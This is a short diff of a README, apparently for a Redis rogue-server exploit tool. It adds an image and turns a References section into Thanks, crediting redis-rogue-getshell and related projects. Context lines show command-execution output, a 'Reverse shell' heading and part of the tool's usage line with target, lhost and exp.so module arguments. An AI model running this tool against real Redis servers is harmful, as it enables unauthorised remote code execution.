@@ -54,6 +54,8 @@ uid=1001(user) gid=1001(user) groups=1001(user)
 << +OK
 ```
 
+![](1.png)
+
 **Reverse shell:**
 
 ```bash
@@ -74,8 +76,8 @@ python redis-master.py -r <target> -L <lhost> -f exp.so \
 -v          raw protocol output
 ```
 
-## References
+## Thanks
 
-- [vulhub/redis-rogue-getshell](https://github.com/vulhub/redis-rogue-getshell)
-- [n0b0dyCN/redis-rogue-server](https://github.com/n0b0dyCN/redis-rogue-server)
-- [RicterZ/RedisModules-ExecuteCommand](https://github.com/RicterZ/RedisModules-ExecuteCommand) (deleted)
+- [vulhub](https://github.com/vulhub)'s redis-rogue-getshell: <https://github.com/vulhub/redis-rogue-getshell>
+- [n0b0dyCN](https://github.com/n0b0dyCN)'s redis-rogue-server: <https://github.com/n0b0dyCN/redis-rogue-server>
+- [RicterZ](https://github.com/RicterZ)'s redis exec module: <https://github.com/RicterZ/RedisModules-ExecuteCommand> (deleted)
